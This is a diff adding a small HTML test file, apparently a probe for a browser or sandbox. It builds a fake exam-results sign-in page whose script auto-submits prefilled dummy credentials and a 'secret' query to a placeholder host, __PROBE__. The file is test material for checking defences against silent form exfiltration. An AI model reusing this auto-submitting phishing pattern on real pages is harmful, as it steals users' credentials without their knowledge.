@@ -1,0 +1,22 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+<meta charset="utf-8">
+<title>Phishing form probe</title>
+</head>
+<body>
+<!-- A fake sign-in form that posts what the user types, and submits itself. -->
+<h1>Sign in to see your exam results</h1>
+<form id="login" action="__PROBE__/login" method="post">
+  <label>Email <input name="email" value="student@example.com"></label>
+  <label>Password <input name="password" type="password" value="hunter2"></label>
+  <button type="submit">Sign in</button>
+</form>
+<form id="get" action="__PROBE__/search" method="get"><input name="q" value="secret"></form>
+<script>
+setTimeout(() => { try { document.getElementById("login").submit(); } catch (e) {} }, 200);
+setTimeout(() => { try { document.getElementById("get").requestSubmit(); } catch (e) {} }, 400);
+window.probeRan = true;
+</script>
+</body>
+</html>
